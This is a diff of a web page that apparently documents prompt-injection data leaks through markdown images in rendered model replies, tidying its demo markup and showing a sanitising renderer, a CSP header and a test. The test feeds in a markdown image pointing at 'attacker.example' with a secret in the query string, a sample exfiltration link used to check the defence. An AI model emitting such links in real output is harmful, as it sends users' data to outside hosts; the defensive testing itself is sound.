@@ -90,37 +90,7 @@ relatedCases: []
     </p>
   </div>
 
-  <section class="case-demo"
-           aria-label="Model output rendered with raw HTML and remote images (broken) versus escaped and allowlisted rendering (fixed)"
-           data-required="true"
-           data-demo-type="toggle"
-           data-demo-slug="prompt-injection-xss">
-
-    <div class="case-demo__header">
-      <span class="case-demo__title">Interactive demo</span>
-    </div>
-
-    <div class="case-demo__body">
-      <noscript>
-        <div class="case-demo__noscript">
-          <p><strong>Demo requires JavaScript.</strong> This demo renders the same model reply with a naive and a safe markdown renderer and lists the leaks.</p>
-        </div>
-      </noscript>
-
-      <div class="case-demo__interactive" hidden>
-        <div class="case-demo__controls" role="group" aria-label="Demo controls">
-          <button type="button" class="case-demo__btn" data-demo-state="broken" aria-pressed="false">
-            Raw HTML, any image
-          </button>
-          <button type="button" class="case-demo__btn" data-demo-state="fixed" aria-pressed="true">
-            Escaped, allowlisted
-          </button>
-        </div>
-        <p class="case-demo__state-label" aria-live="polite">Showing: Escaped, allowlisted</p>
-        <div class="case-demo__viewport" id="demo-viewport"></div>
-      </div>
-    </div>
-  </section>
+  {% demo {"title":"Model output rendered with raw HTML and remote images (broken) versus escaped and allowlisted rendering (fixed)","type":"toggle","noscript":"<strong>Demo requires JavaScript.</strong> This demo renders the same model reply with a naive and a safe markdown renderer and lists the leaks.","broken":"Raw HTML, any image","fixed":"Escaped, allowlisted","label":"Showing: Escaped, allowlisted"} %}{% enddemo %}
 </section>
 
 {# ── Chapter: FE Depth ── #}
@@ -140,7 +110,7 @@ relatedCases: []
     <p>
       The same reply is dangerous in more places than the chat: emails, notifications and exported documents all render it. Sanitise at every place output is turned into HTML.
     </p>
-    <pre style="overflow-x:auto;background:var(--casebook-surface-2);padding:12px;border-radius:8px;font-size:0.8125rem;"><code>import { marked } from 'marked';
+    <pre class="case-code"><code>import { marked } from 'marked';
 import DOMPurify from 'dompurify';
 
 const IMG_HOSTS = new Set(['cdn.example-app.com']);
@@ -162,7 +132,7 @@ export function renderReply(markdown) {
 
 // response header, as the second layer
 // Content-Security-Policy: img-src 'self' https://cdn.example-app.com</code></pre>
-    <pre style="overflow-x:auto;background:var(--casebook-surface-2);padding:12px;border-radius:8px;font-size:0.8125rem;"><code>test('an image pointing elsewhere never becomes an &lt;img&gt;', () =&gt; {
+    <pre class="case-code"><code>test('an image pointing elsewhere never becomes an &lt;img&gt;', () =&gt; {
   const frag = renderReply('Good desk. ![x](https://attacker.example/log?d=secret)');
   expect(frag.querySelector('img')).toBeNull();
   expect(frag.textContent).toContain('attacker.example');
